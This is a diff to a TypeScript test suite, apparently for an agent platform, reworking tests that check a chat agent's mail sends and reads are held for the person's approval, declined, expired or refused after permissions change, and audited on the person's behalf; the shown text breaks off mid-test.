@@ -1,22 +1,30 @@
 import type { AuditEvent } from "@grasp-os/shared/audit";
 import { connectErrors } from "@grasp-os/shared/connect";
-import { permissionErrors } from "@grasp-os/shared/permissions";
+import type { PendingAction } from "@grasp-os/shared/connect";
 import { env } from "cloudflare:workers";
 import { describe, expect, it, vi } from "vite-plus/test";
 import { z } from "zod";
 
+import { chatAgentId } from "../src/agent-scope.ts";
 import { withheldResult } from "../src/agent.ts";
 import { turnRecallMethod } from "../src/brain-search.ts";
 import { codeLimits, utf8Bytes } from "../src/code-mode.ts";
 import { newTeam } from "./admin-teams.ts";
 import {
+  askDeclining,
+  askHolding,
+  chatObjectOf,
   chatOf,
   codeResults,
   codeStep,
   model,
   readResult,
-  returnedText,
+  refusingCallsOf,
+  returnedOf,
   says,
+  setObjectEnv,
+  turnEnded,
+  waitingStep,
 } from "./agent-chat.ts";
 import { requestGranted } from "./apps.ts";
 import { allEvents } from "./audit-events.ts";
@@ -24,7 +32,6 @@ import { chooseAudience } from "./brain-audiences.ts";
 import { heldFor } from "./held-in-connect.ts";
 import { mockIdp } from "./idp.ts";
 import { mailConnection, mailWithSearch } from "./mail-connection.ts";
-import { fakeProvider } from "./model-provider.ts";
 import { outcome, signedInApi } from "./sign-in.ts";
 import { connectDb } from "./test-env.ts";
 
@@ -61,15 +68,21 @@ const setUp = async (...replies: Parameters<typeof chatOf>[1][]) => {
   return { person, admin, mail, chat, grant };
 };
 
-/** The audit events of the chat's agent, once `done` holds for them. */
+/**
+ * The audit events of the chats' agent acting for `personId`, whose chat
+ * a test asks in, once `done` holds for them.
+ */
 const eventsOf = async (
-  agentId: string,
+  personId: string,
   done: (events: AuditEvent[]) => boolean
 ): Promise<AuditEvent[]> => {
   const mine = async () => {
     const events = await allEvents();
     return events.filter(
-      ({ actor }) => actor.type === "agent" && actor.agentId === agentId
+      ({ actor }) =>
+        actor.type === "agent" &&
+        actor.agentId === chatAgentId &&
+        actor.onBehalfOf === personId
     );
   };
   await vi.waitFor(
@@ -81,21 +94,94 @@ const eventsOf = async (
   return await mine();
 };
 
-/** What a held call returned to the chat's code, as the model read it. */
-const pendingOf = (id: string | undefined) =>
-  JSON.stringify({ returned: { output: null, pending: { id } } });
+type Person = Awaited<ReturnType<typeof signedInApi>>;
+type Chat = Awaited<ReturnType<typeof chatOf>>;
 
-/** The subject of the mail a call sent, from its input as JSON text. */
-const subjectOf = (input: string | null): string | null =>
-  input === null
-    ? null
-    : z.object({ subject: z.string() }).parse(JSON.parse(input)).subject;
-
-/** The model reads how the held call `id` ended, or why it can't. */
-const outcomeOf = (id: string) =>
-  codeStep(
-    `export default async (self, env) => { try { return await env.connections.outcome(${JSON.stringify(id)}); } catch (error) { return error.message; } };`
+/**
+ * Approves the one call the step `asked` in `chat` holds, once `meanwhile`
+ * ran (the person left an audience, say), then declines it as it waits
+ * again: why its confirmation was refused, and the call, once the turn
+ * ended.
+ */
+const refusedOnApproval = async (
+  person: Person,
+  chat: Chat,
+  asked: Promise<{ outcome: string }>,
+  meanwhile: () => Promise<unknown>
+) => {
+  const waiting = await asked;
+  expect(waiting.outcome).toBe("waiting");
+  const {
+    step,
+    held: [held],
+  } = await waitingStep(person, chat.chat.id);
+  if (held === undefined) {
+    throw new Error("Expected a held call");
+  }
+  await meanwhile();
+  await person.api.chats.decide(chat.chat.id, step.step, [
+    { id: held.id, decision: "approve", inputHash: held.inputHash },
+  ]);
+  const again = await vi.waitFor(
+    async () => {
+      const read = await person.api.chats.heldStep(chat.chat.id);
+      expect(read?.calls[0]?.reason).toBeTruthy();
+      return read;
+    },
+    { timeout: 20_000, interval: 50 }
   );
+  await person.api.chats.decide(chat.chat.id, again?.step ?? "", [
+    { id: held.id, decision: "decline" },
+  ]);
+  await turnEnded(chat);
+  return { held, refused: again?.calls[0]?.reason };
+};
+
+/**
+ * Runs `asking`, a question whose turn's code steps hold `steps` times one
+ * after another, each waiting on its person: each step's calls are
+ * declined as it waits, once `seen` read them as `pendingActions` lists
+ * them. What the turn ends in once it went on (`turnEnded`).
+ */
+const decliningEach = async (
+  person: Person,
+  chat: Chat,
+  asking: Promise<{ outcome: string }>,
+  steps: number,
+  seen: (held: PendingAction[]) => void
+): Promise<string> => {
+  const asked = await asking;
+  expect(asked.outcome).toBe("waiting");
+  const decided = new Set<string>();
+  for (let index = 0; index < steps; index += 1) {
+    // oxlint-disable-next-line no-await-in-loop -- one step at a time
+    const step = await vi.waitFor(
+      async () => {
+        const found = await person.api.chats.heldStep(chat.chat.id);
+        if (found === null || decided.has(found.step)) {
+          throw new Error("The next step doesn't wait yet");
+        }
+        return found;
+      },
+      { timeout: 20_000, interval: 50 }
+    );
+    decided.add(step.step);
+    // oxlint-disable-next-line no-await-in-loop -- one step at a time
+    const listed = await person.api.pendingActions.list();
+    seen(
+      step.calls.flatMap(
+        ({ id }) => listed.find((each) => each.id === id) ?? []
+      )
+    );
+    // oxlint-disable-next-line no-await-in-loop -- one step at a time
+    await person.api.chats.decide(
+      chat.chat.id,
+      step.step,
+      step.calls.map(({ id }) => ({ id, decision: "decline" as const }))
+    );
+  }
+  return await turnEnded(chat);
+};
 
 /** What the chat's code steps returned, as the model read them. */
 const texts = async (
@@ -105,15 +191,6 @@ const texts = async (
   const results = await codeResults(stub, chatId);
   return results.map(({ text }) => text);
 };
-
-/** The events that record a read of a held call's outcome, or the call held. */
-const reads = (all: AuditEvent[]) =>
-  all.filter(
-    ({ action, detail }) =>
-      (action === "agent.call" && detail.method === "connections.outcome") ||
-      (action === "connection.call" &&
-        ["held", "replayed"].includes(String(detail.outcome)))
-  );
 
 /** The hour and minute `at` reads in `timeZone`, as `HH:MM`. */
 const clockIn = (timeZone: string, at: string | undefined): string =>
@@ -128,50 +205,60 @@ const clockIn = (timeZone: string, at: string | undefined): string =>
 
 const dayMs = 24 * 60 * 60 * 1000;
 
+/** A web address the model wrote: a read whose input names it is held as a visit. */
+const visited = "https://invoices.example/invoice";
+/** Any held call's ID, as a step's result names it. */
+const someId: unknown = expect.any(String);
+
 describe("a chat's connections", setUpTime, () => {
   it("hold a write, with no key of the model's, for the person to confirm, and send it once when they do", async () => {
     const { person, mail, chat, grant } = await setUp(
       codeStep(
-        `export default async (self, env) => await env.connections.call("MAIL", "mail.send", ${JSON.stringify(invoiceMail)});`
+        `export default async (self, env) => (await env.connections.call("MAIL", "mail.send", ${JSON.stringify(invoiceMail)})).pending !== null;`
       ),
-      says("It waits for you to confirm it.")
+      says("Sent.")
     );
     await grant(mail.id, "MAIL");
 
-    await chat.ask("Send Ben the invoice.");
-
-    const [held, ...others] = await person.api.pendingActions.list();
-    expect({
-      result: await codeResults(chat.stub, chat.chat.id),
-      held: held?.input,
-      others: others.length,
-      sent: await mail.did(),
-    }).toStrictEqual({
-      result: [
-        {
-          isError: false,
-          text: pendingOf(held?.id),
-        },
-      ],
-      held: JSON.stringify(invoiceMail),
-      others: 0,
-      sent: { calls: 0, sent: [] },
-    });
-
-    await person.api.pendingActions.confirm(
-      held?.id ?? "",
-      held?.inputHash ?? ""
+    let before: unknown;
+    let again = "";
+    await askHolding(
+      person,
+      chat,
+      chat.ask("Send Ben the invoice."),
+      async ({ held: [held], step }) => {
+        const others = await person.api.pendingActions.list();
+        before = {
+          held: held?.input,
+          others: others.length - 1,
+          sent: await mail.did(),
+        };
+        await person.api.pendingActions.confirm(
+          held?.id ?? "",
+          held?.inputHash ?? ""
+        );
+        // Taken: it can't be confirmed, and so sent, a second time.
+        again = await outcome(
+          person.api.pendingActions.confirm(
+            held?.id ?? "",
+            held?.inputHash ?? ""
+          )
+        );
+        return step;
+      }
     );
-    // Taken: it can't be confirmed, and so sent, a second time.
-    await expect(
-      outcome(
-        person.api.pendingActions.confirm(held?.id ?? "", held?.inputHash ?? "")
-      )
-    ).resolves.toBe("connect.pending_not_found");
     expect({
+      before,
+      again,
       waiting: await person.api.pendingActions.list(),
       sent: await mail.did(),
     }).toStrictEqual({
+      before: {
+        held: JSON.stringify(invoiceMail),
+        others: 0,
+        sent: { calls: 0, sent: [] },
+      },
+      again: "connect.pending_not_found",
       waiting: [],
       sent: { calls: 1, sent: [invoiceMail] },
     });
@@ -198,14 +285,26 @@ describe("a chat's connections", setUpTime, () => {
     );
     await grant(mail.id, "MAIL");
 
-    await chat.ask("Find the mail about the contract.");
+    let held: string[] = [];
+    await askHolding(
+      person,
+      chat,
+      chat.ask("Find the mail about the contract."),
+      async ({ step, held: waiting }) => {
+        held = waiting.map(({ input }) => input);
+        await person.api.chats.decide(
+          chat.chat.id,
+          step.step,
+          waiting.map(({ id }) => ({ id, decision: "decline" as const }))
+        );
+      }
+    );
 
     const [read, computed] = await texts(chat.stub, chat.chat.id);
-    const held = await person.api.pendingActions.list();
     expect({
       read: readResult(read),
       computed: readResult(computed),
-      held: held.map(({ input }) => input),
+      held,
       sent: await mail.did(),
     }).toStrictEqual({
       read: {
@@ -365,7 +464,7 @@ describe("a chat's connections", setUpTime, () => {
     // refused before connect as the agent's, the calls connect took by
     // connect.
     const events = await eventsOf(
-      chat.agent.agentId,
+      chat.personId,
       (all) =>
         all.filter(
           ({ action, detail }) =>
@@ -477,7 +576,7 @@ describe("a chat's connections", setUpTime, () => {
     // The one refused before connect, by core, once; the one connect took,
     // by connect alone.
     const events = await eventsOf(
-      chat.agent.agentId,
+      chat.personId,
       (all) =>
         all.filter(
           ({ action, detail }) =>
@@ -503,218 +602,92 @@ describe("a chat's connections", setUpTime, () => {
     ]);
   });
 
-  it("find the same held write when the model asks for it again while it waits, whatever options it passes, and hold a new one once it is decided", async () => {
+  it("find the same held write when the code asks for it again while it waits, whatever options it passes, and hold a new one once it is decided", async () => {
     // A fourth argument, as the API once took a key there, is ignored: two
     // keys don't make two actions.
-    const send = (key: string) =>
-      codeStep(
-        `export default async (self, env) => await env.connections.call("MAIL", "mail.send", ${JSON.stringify(invoiceMail)}, { idempotencyKey: "${key}" });`
-      );
+    const twice = codeStep(
+      `export default async (self, env) => { const ids = []; for (const key of ["first", "second"]) { ids.push((await env.connections.call("MAIL", "mail.send", ${JSON.stringify(invoiceMail)}, { idempotencyKey: key })).pending.id); } return ids; };`
+    );
     const { person, mail, chat, grant } = await setUp(
-      send("first"),
-      says("It waits for you."),
-      send("second"),
-      says("It still waits for you."),
-      send("third"),
-      says("I asked anew.")
+      twice,
+      says("You declined it."),
+      twice,
+      says("You declined it again.")
     );
     await grant(mail.id, "MAIL");
+    const declineAll = async ({ held }: { held: { id: string }[] }) => {
+      for (const { id } of held) {
+        // oxlint-disable-next-line no-await-in-loop -- one after another
+        await person.api.pendingActions.decline(id);
+      }
+    };
 
-    await chat.ask("Send Ben the invoice.");
-    await chat.ask("Try again.");
-    const waiting = await person.api.pendingActions.list();
-    const [held] = waiting;
-    await person.api.pendingActions.decline(held?.id ?? "");
-    await chat.ask("Once more.");
+    await askHolding(
+      person,
+      chat,
+      chat.ask("Send Ben the invoice."),
+      declineAll
+    );
+    await askHolding(person, chat, chat.ask("Once more."), declineAll);
 
-    const anew = await person.api.pendingActions.list();
-    const results = await codeResults(chat.stub, chat.chat.id);
+    const results = await texts(chat.stub, chat.chat.id);
+    const returned = results.map((text) => readResult(text).returned);
+    const [first, second] = returned;
     expect({
-      waiting: waiting.map(({ input }) => input),
-      anew: anew.map(({ input }) => input),
-      sameAction: anew[0]?.id === held?.id,
-      results: results.map(({ text }) => text),
+      sameInStep: returned.map((ids) =>
+        Array.isArray(ids) ? new Set(ids).size : 0
+      ),
+      anew: JSON.stringify(first) !== JSON.stringify(second),
       sent: await mail.did(),
     }).toStrictEqual({
-      waiting: [JSON.stringify(invoiceMail)],
-      anew: [JSON.stringify(invoiceMail)],
-      sameAction: false,
-      results: [
-        pendingOf(held?.id),
-        pendingOf(held?.id),
-        pendingOf(anew[0]?.id),
-      ],
+      sameInStep: [1, 1],
+      anew: true,
       sent: { calls: 0, sent: [] },
     });
   });
 
-  it("read how a held call ended by its ID: a read held in a restricted chat, once its person confirmed it, and only in the chat that asked", async () => {
+  it("hand the step a read held as a visit once its person confirmed it, as that connection's data", async () => {
     const { person, mail, chat, grant } = await setUp(
       codeStep(
-        `export default async (self, env) => {
-          const held = await env.connections.call("MAIL", "mail.search", { query: "invoice" });
-          return { held: held.output, now: await env.connections.outcome(held.pending.id) };
-        };`
+        `export default async (self, env) => (await env.connections.call("MAIL", "mail.search", { query: ${JSON.stringify(visited)} })).output;`
       ),
-      says("It waits for you.")
+      says("Found it.")
     );
     await grant(mail.id, "MAIL");
-    // The chat has read restricted data: on a Composio connection every
-    // call from it is held now, a read too.
-    await chat.stub.restrictChat(chat.chat.id);
 
-    await chat.ask("Find the invoice.");
-    const [held] = await person.api.pendingActions.list();
-    const id = held?.id ?? "";
-    const searchedBefore = await mail.searched();
-    await person.api.pendingActions.confirm(id, held?.inputHash ?? "");
-
-    await fakeProvider(
-      outcomeOf(id),
-      says("Found it."),
-      outcomeOf(id),
-      says("No.")
+    let searchedBefore: string[] = [];
+    await askHolding(
+      person,
+      chat,
+      chat.ask("Find the invoice."),
+      async ({ held: [held] }) => {
+        searchedBefore = await mail.searched();
+        await person.api.pendingActions.confirm(
+          held?.id ?? "",
+          held?.inputHash ?? ""
+        );
+      }
     );
-    await chat.ask("What did it find?");
-    // Another chat of the same person and agent, and another person's chat.
-    const other = await chat.stub.createChat("Other", person.userId, chat.id);
-    await chat.stub.ask(other.id, { text: "What did it find?", model });
-    const ben = await signedInApi(idp, "user");
-    const bens = await chatOf(ben.userId, outcomeOf(id), says("No."));
-    await bens.ask("What did it find?");
 
-    const notFound = connectErrors.create("connect.pending_not_found").message;
-    const found = { messages: ["invoice-1"] };
-    const mine = await texts(chat.stub, chat.chat.id);
+    const [result] = await texts(chat.stub, chat.chat.id);
     expect({
       searchedBefore,
       searched: await mail.searched(),
-      mine: mine.map((text) => readResult(text)),
-      otherChat: await texts(chat.stub, other.id),
-      bens: await texts(bens.stub, bens.chat.id),
+      result: readResult(result),
     }).toStrictEqual({
       searchedBefore: [],
-      searched: ["invoice"],
-      mine: [
-        {
-          returned: {
-            held: null,
-            now: { status: "waiting", output: null, error: null },
+      searched: [visited],
+      result: {
+        readFrom: [`connection ${mail.id} (mail.search)`],
+        returned: null,
+        held: [
+          {
+            id: someId,
+            action: "mail.search",
+            output: { messages: [`${visited}-1`] },
           },
-        },
-        {
-          readFrom: [`connection ${mail.id} (mail.search)`],
-          returned: { status: "done", output: found, error: null },
-        },
-      ],
-      otherChat: [returnedText(notFound)],
-      bens: [returnedText(notFound)],
-    });
-    // Each read is recorded once: by connect as a call (still held, then
-    // handed over as a repeat's answer), and what never reached connect as
-    // a call, by core.
-    const events = await eventsOf(
-      chat.agent.agentId,
-      (all) => reads(all).length === 4
-    );
-    expect(
-      reads(events)
-        .map(
-          ({ action, detail }) =>
-            `${action} ${String(detail.outcome)} ${String(detail.reason ?? "")}`
-        )
-        .toSorted()
-    ).toStrictEqual([
-      "agent.call refused connect.pending_not_found",
-      // The call itself, held, and the read of it while it waited.
-      "connection.call held ",
-      "connection.call held ",
-      "connection.call replayed ",
-    ]);
-  });
-
-  it("read how a held write whose answer was lost ended once its person said what became of it: won't be sent again, or may be sent once more", async () => {
-    const person = await signedInApi(idp, "user");
-    const admin = await signedInApi(idp, "admin");
-    // Both sends go out, and their answers are lost.
-    const mail = await mailConnection(["lost", "lost"], ["mail.send"], {
-      audience: "everyone",
-    });
-    const send = (subject: string) =>
-      codeStep(
-        `export default async (self, env) => await env.connections.call("MAIL", "mail.send", ${JSON.stringify({ ...invoiceMail, subject })});`
-      );
-    const chat = await chatOf(
-      person.userId,
-      send("First"),
-      says("It waits for you."),
-      send("Second"),
-      says("It waits for you too.")
-    );
-    await requestGranted(idp, admin, {
-      subject: chat.agent,
-      object: { type: "connection", connectionId: mail.id },
-      actions: ["mail.send"],
-      binding: "MAIL",
-    });
-    await chat.ask("Send Ben the first invoice.");
-    await chat.ask("Send Ben the second invoice.");
-    const held = await person.api.pendingActions.list();
-    const ids = held.map(({ id }) => id).toSorted();
-    const confirmed = await Promise.all(
-      held.map(
-        async ({ id, inputHash }) =>
-          await outcome(person.api.pendingActions.confirm(id, inputHash))
-      )
-    );
-    const lost = await person.api.unknownOutcomes.list();
-    const first = lost.find(({ input }) => subjectOf(input) === "First");
-    const second = lost.find(({ input }) => subjectOf(input) === "Second");
-    if (first === undefined || second === undefined) {
-      throw new Error("Expected both sends of unknown outcome");
-    }
-    await person.api.unknownOutcomes.resolve(
-      first.key,
-      "happened",
-      first.claim
-    );
-    await person.api.unknownOutcomes.resolve(
-      second.key,
-      "not_happened",
-      second.claim
-    );
-    const heldIdOf = (subject: string): string =>
-      held.find(({ input }) => subjectOf(input) === subject)?.id ?? "";
-    await fakeProvider(
-      outcomeOf(heldIdOf("First")),
-      outcomeOf(heldIdOf("Second")),
-      says("One went, one may go again.")
-    );
-    await chat.ask("What became of them?");
-
-    const results = await texts(chat.stub, chat.chat.id);
-    const did = await mail.did();
-    expect({
-      ids: ids.length,
-      confirmed,
-      read: results.slice(-2),
-      sent: did.sent.length,
-    }).toStrictEqual({
-      ids: 2,
-      confirmed: ["connect.outcome_unknown", "connect.outcome_unknown"],
-      read: [
-        returnedText({
-          status: "resolved",
-          output: null,
-          error: "connect.resolved_done",
-        }),
-        returnedText({
-          status: "resolved",
-          output: null,
-          error: "connect.resolved_not_done",
-        }),
-      ],
-      sent: 2,
+        ],
+      },
     });
   });
 
@@ -730,9 +703,9 @@ describe("a chat's connections", setUpTime, () => {
     const chat = await chatOf(
       person.userId,
       codeStep(
-        `export default async (self, env) => await env.connections.call("INVOICES", "mail.search", { query: "invoice" });`
+        `export default async (self, env) => (await env.connections.call("INVOICES", "mail.search", { query: ${JSON.stringify(visited)} })).output;`
       ),
-      says("It waits for you.")
+      says("No.")
     );
     const permissionFor = async (binding: string, resource: string) =>
       await requestGranted(idp, admin, {
@@ -741,24 +714,110 @@ describe("a chat's connections", setUpTime, () => {
         actions: ["mail.search"],
         binding,
       });
-    const invoices = await permissionFor("INVOICES", "invoice");
+    const invoices = await permissionFor("INVOICES", visited);
     await permissionFor("OTHER", "other");
-    await chat.stub.restrictChat(chat.chat.id);
 
-    await chat.ask("Find the invoice.");
-    const [held] = await person.api.pendingActions.list();
-    const id = held?.id ?? "";
-    await person.api.pendingActions.confirm(id, held?.inputHash ?? "");
-
+    const asked = await chat.ask("Find the invoice.");
+    const {
+      step,
+      held: [held],
+    } = await waitingStep(person, chat.chat.id, 1);
+    // Confirmed where the step isn't told (its chat's object refuses to
+    // hear it), so it reads how connect ended it only after what follows.
+    const restore = await setObjectEnv(chat.stub, {
+      CHAT_SESSIONS: refusingCallsOf(env.CHAT_SESSIONS, "heldDecided"),
+    });
+    try {
+      await person.api.pendingActions.confirm(
+        held?.id ?? "",
+        held?.inputHash ?? ""
+      );
+    } finally {
+      await restore();
+    }
     // The permission for that resource goes; one for another stays.
     await admin.api.permissions.revoke(invoices);
-    await fakeProvider(outcomeOf(id), says("No."));
-    await chat.ask("What did it find?");
-
-    await expect(texts(chat.stub, chat.chat.id)).resolves.toStrictEqual([
-      returnedText({ output: null, pending: { id } }),
-      returnedText(permissionErrors.create("permission.denied").message),
+    await person.api.chats.decide(chat.chat.id, step.step, [
+      {
+        id: held?.id ?? "",
+        decision: "approve",
+        inputHash: held?.inputHash ?? "",
+      },
     ]);
+    await turnEnded(chat);
+
+    const [result] = await texts(chat.stub, chat.chat.id);
+    expect({
+      asked: asked.outcome,
+      searched: await mail.searched(),
+      held: readResult(result).held,
+    }).toStrictEqual({
+      asked: "waiting",
+      searched: [visited],
+      held: [
+        {
+          id: held?.id,
+          action: "",
+          error: "connect.outcome_unknown",
+          output: null,
+        },
+      ],
+    });
+  });
+
+  it("tell the step a held write whose answer was lost may or may not have been carried out, and never send it again", async () => {
+    const person = await signedInApi(idp, "user");
+    const admin = await signedInApi(idp, "admin");
+    // The send goes out, and its answer is lost.
+    const mail = await mailConnection(["lost"], ["mail.send"], {
+      audience: "everyone",
+    });
+    const chat = await chatOf(
+      person.userId,
+      codeStep(
+        `export default async (self, env) => (await env.connections.call("MAIL", "mail.send", ${JSON.stringify(invoiceMail)})).pending !== null;`
+      ),
+      says("It may have gone.")
+    );
+    await requestGranted(idp, admin, {
+      subject: chat.agent,
+      object: { type: "connection", connectionId: mail.id },
+      actions: ["mail.send"],
+      binding: "MAIL",
+    });
+    let confirmed = "";
+    await askHolding(
+      person,
+      chat,
+      chat.ask("Send Ben the invoice."),
+      async ({ held: [held] }) => {
+        confirmed = await outcome(
+          person.api.pendingActions.confirm(
+            held?.id ?? "",
+            held?.inputHash ?? ""
+          )
+        );
+      }
+    );
+
+    const [result] = await texts(chat.stub, chat.chat.id);
+    const did = await mail.did();
+    expect({
+      confirmed,
+      held: readResult(result).held,
+      sent: did.sent.length,
+    }).toStrictEqual({
+      confirmed: "connect.outcome_unknown",
+      held: [
+        {
+          id: someId,
+          action: "mail.send",
+          error: "connect.outcome_unknown",
+          output: null,
+        },
+      ],
+      sent: 1,
+    });
   });
 
   it.each([
@@ -874,7 +933,7 @@ describe("a chat's connections", setUpTime, () => {
     ]);
     // Audited by the agent for its person, as one event: the read the
     // revoked grant held, counted, never what it found.
-    const events = await eventsOf(chat.agent.agentId, (found) =>
+    const events = await eventsOf(chat.personId, (found) =>
       found.some(({ action }) => action === "chat.history_withheld")
     );
     expect(
@@ -898,15 +957,14 @@ describe("a chat's connections", setUpTime, () => {
     const send = codeStep(
       `export default async (self, env) => await env.connections.call("MAIL", "MAIL_SEND", ${JSON.stringify(invoiceMail)});`
     );
-    const waits = says("It waits for you to confirm it.");
-    // One turn in the Teams chat, then one in the web chat, then one more
-    // in the Teams chat once its write ended.
+    // One turn in the Teams chat, then one in the web chat, each waiting
+    // on its write; the Teams one goes on once its write ended, and the
+    // web one once it is declined.
     const { person, admin, chat } = await setUp(
       send,
-      waits,
       send,
-      waits,
-      says("It ended.")
+      says("It ended."),
+      says("Not sent.")
     );
     const timeZone = "Pacific/Auckland";
     await admin.api.organization.update({ timeZone });
@@ -925,13 +983,12 @@ describe("a chat's connections", setUpTime, () => {
     const teams = await chat.stub.createChat(
       "Questions",
       person.userId,
-      chat.id,
       undefined,
       "teams"
     );
     const asked = "Send ben@acme.test the invoice.";
-    await chat.stub.ask(teams.id, { text: asked, model });
-    await chat.ask(asked);
+    const askedThere = await chat.stub.ask(teams.id, { text: asked, model });
+    const askedHere = await chat.ask(asked);
 
     // Where each was held: the Teams chat's in a chat app, the web chat's
     // in Grasp.
@@ -948,11 +1005,13 @@ describe("a chat's connections", setUpTime, () => {
     );
     const endsIn = Date.parse(fromTeams?.endsAt ?? "") - Date.now();
     expect({
+      waiting: [askedThere.outcome, askedHere.outcome],
       held: [fromTeams, fromWeb].every((held) => held !== undefined),
       teams: clockIn(timeZone, fromTeams?.endsAt),
       withinTheDay: endsIn > 0 && endsIn <= dayMs,
       web: fromWeb?.endsAt,
     }).toStrictEqual({
+      waiting: ["waiting", "waiting"],
       held: true,
       teams: "00:00",
       withinTheDay: true,
@@ -972,28 +1031,39 @@ describe("a chat's connections", setUpTime, () => {
         )
       )
     ).resolves.toBe("connect.pending_expired");
-    // Its chat's agent is told it ended; the web chat's still waits.
-    // It reads that with its next request there.
-    await chat.stub.ask(teams.id, { text: "Did it go?", model });
-    const sent = chat.provider.requests.map(({ body }) => JSON.stringify(body));
+    // Its step is told it ended, and goes on to answer; the web chat's
+    // still waits.
+    const ended = await turnEnded({
+      id: chat.id,
+      stub: chat.stub,
+      chat: teams,
+    });
+    const [result] = await codeResults(chat.stub, teams.id);
     const after = await person.api.pendingActions.list();
     expect({
+      ended,
+      held: readResult(result?.text).held,
       sent: await mail.did(),
       waiting: after.map(({ id }) => id),
-      told: sent.some(
-        (body) =>
-          body.includes("Did it go?") &&
-          body.includes(
-            `pending ID ${fromTeams?.id}), was decided. It waited past the end of the company's day`
-          )
-      ),
-      toldWeb: sent.some((body) => body.includes(`pending ID ${fromWeb?.id})`)),
     }).toStrictEqual({
+      ended: "It ended.",
+      held: [
+        {
+          id: fromTeams?.id,
+          action: "MAIL_SEND",
+          notRun:
+            "it waited past the end of the company's day, so it ended: ask for it afresh, with today's values, if it is still wanted",
+        },
+      ],
       sent: { calls: 0, sent: [] },
       waiting: [fromWeb?.id],
-      told: true,
-      toldWeb: false,
     });
+    // Settled: the web chat's is declined, and its turn goes on too.
+    const { step } = await waitingStep(person, chat.chat.id);
+    await person.api.chats.decide(chat.chat.id, step.step, [
+      { id: fromWeb?.id ?? "", decision: "decline" },
+    ]);
+    await expect(turnEnded(chat)).resolves.toBe("Not sent.");
   });
 });
 
@@ -1037,7 +1107,7 @@ describe("a person's own connections in their own chat", setUpTime, () => {
       ),
       read: read?.text.includes(`${marker}-1`),
       searched: await mail.searched(),
-      marked: await chat.stub.isChatPrivateRead(chat.chat.id),
+      marked: await chatObjectOf(chat.stub, chat.chat.id).isPrivateRead(),
     }).toStrictEqual({
       listed: true,
       read: true,
@@ -1070,7 +1140,11 @@ describe("a person's own connections in their own chat", setUpTime, () => {
       actions: ["mail.send"],
       binding: "MAIL",
     });
-    await chat.ask("What can you reach, then send the invoice.");
+    await askDeclining(
+      person,
+      chat,
+      "What can you reach, then send the invoice."
+    );
 
     const [listed, sent] = await codeResults(chat.stub, chat.chat.id);
     const did = await mail.did();
@@ -1085,12 +1159,12 @@ describe("a person's own connections in their own chat", setUpTime, () => {
           tools: { "read-own": 1 },
         })
       ),
-      held: sent?.text,
+      held: returnedOf(sent?.text),
       sent: did.sent,
     }).toStrictEqual({
       named: true,
       listed: true,
-      held: returnedText(true),
+      held: true,
       sent: [],
     });
   });
@@ -1235,9 +1309,26 @@ describe(
         calling(mail.id, "mail.send", invoiceMail),
         says("Found it.")
       );
-      await chat.ask("Find the mail, then send the invoice.");
+      let held: unknown;
+      await askHolding(
+        person,
+        chat,
+        chat.ask("Find the mail, then send the invoice."),
+        async ({ step, held: [waiting] }) => {
+          const { sent: did } = await mail.did();
+          held = {
+            connectionId: waiting?.connectionId,
+            action: waiting?.action,
+            did,
+          };
+          await person.api.chats.decide(chat.chat.id, step.step, [
+            { id: waiting?.id ?? "", decision: "decline" },
+          ]);
+        }
+      );
 
       const [listed, read, sent] = await codeResults(chat.stub, chat.chat.id);
+      const { sent: did } = await mail.did();
       const event = await vi.waitFor(
         async () => {
           const events = await allEvents();
@@ -1255,8 +1346,6 @@ describe(
         },
         { timeout: 10_000, interval: 50 }
       );
-      const did = await mail.did();
-      const [held] = await person.api.pendingActions.list();
       expect({
         listed: listed?.text.includes(
           JSON.stringify({
@@ -1267,11 +1356,12 @@ describe(
           })
         ),
         read: read?.text.includes(`${marker}-1`),
-        sent: sent?.text,
-        held: { connectionId: held?.connectionId, action: held?.action },
-        did: did.sent,
+        sent: readResult(sent?.text),
+        held,
+        did,
+        waiting: await person.api.pendingActions.list(),
         // No one person's: it marks nothing.
-        marked: await chat.stub.isChatPrivateRead(chat.chat.id),
+        marked: await chatObjectOf(chat.stub, chat.chat.id).isPrivateRead(),
         audited: {
           onBehalfOf:
             event.actor.type === "agent" ? event.actor.onBehalfOf : null,
@@ -1280,10 +1370,21 @@ describe(
       }).toStrictEqual({
         listed: true,
         read: true,
-        // Held: `calling` returns its output, none while it waits.
-        sent: returnedText(null),
-        held: { connectionId: mail.id, action: "mail.send" },
+        // Held: `calling` returns its output, none while it waits, and
+        // the step's result says how it ended.
+        sent: {
+          returned: null,
+          held: [
+            {
+              id: someId,
+              action: "mail.send",
+              notRun: "the person declined it",
+            },
+          ],
+        },
+        held: { connectionId: mail.id, action: "mail.send", did: [] },
         did: [],
+        waiting: [],
         marked: false,
         audited: { onBehalfOf: person.userId, connection: mail.id },
       });
@@ -1392,51 +1493,65 @@ describe(
       const chat = await chatOf(
         person.userId,
         calling(mail.id, "mail.send", invoiceMail),
-        says("It waits for you.")
+        says("It wasn't sent.")
       );
-      await chat.ask("Send Ben the invoice.");
-      const [held] = await person.api.pendingActions.list();
-      await env.DB.prepare(
-        "DELETE FROM team_members WHERE team_id = ? AND user_id = ?"
-      )
-        .bind(teamId, person.userId)
-        .run();
-      const confirmed = await outcome(
-        person.api.pendingActions.confirm(held?.id ?? "", held?.inputHash ?? "")
+      const { held, refused } = await refusedOnApproval(
+        person,
+        chat,
+        chat.ask("Send Ben the invoice."),
+        async () =>
+          await env.DB.prepare(
+            "DELETE FROM team_members WHERE team_id = ? AND user_id = ?"
+          )
+            .bind(teamId, person.userId)
+            .run()
       );
       const { sent } = await mail.did();
 
-      expect({ held: held?.connectionId, confirmed, did: sent }).toStrictEqual({
+      expect({
+        held: held.connectionId,
+        refused,
+        did: sent,
+        waiting: await person.api.pendingActions.list(),
+      }).toStrictEqual({
         held: mail.id,
-        confirmed: "connect.connection_not_found",
+        refused: "connect.connection_not_found",
         did: [],
+        waiting: [],
       });
     });
 
     it("sends no write held under a grant to the agent once the person left the audience it was asked under", async () => {
       const { person, admin, mail, chat, grant } = await setUp(
         calling("MAIL", "mail.send", invoiceMail),
-        says("It waits for you.")
+        says("It wasn't sent.")
       );
       const teamId = await newTeam(admin, [person]);
       await chooseAudience(admin.api, mail.id, { kind: "team", teamId });
       await grant(mail.id, "MAIL");
-      await chat.ask("Send Ben the invoice.");
-      const [held] = await person.api.pendingActions.list();
-      await env.DB.prepare(
-        "DELETE FROM team_members WHERE team_id = ? AND user_id = ?"
-      )
-        .bind(teamId, person.userId)
-        .run();
-      const confirmed = await outcome(
-        person.api.pendingActions.confirm(held?.id ?? "", held?.inputHash ?? "")
+      const { held, refused } = await refusedOnApproval(
+        person,
+        chat,
+        chat.ask("Send Ben the invoice."),
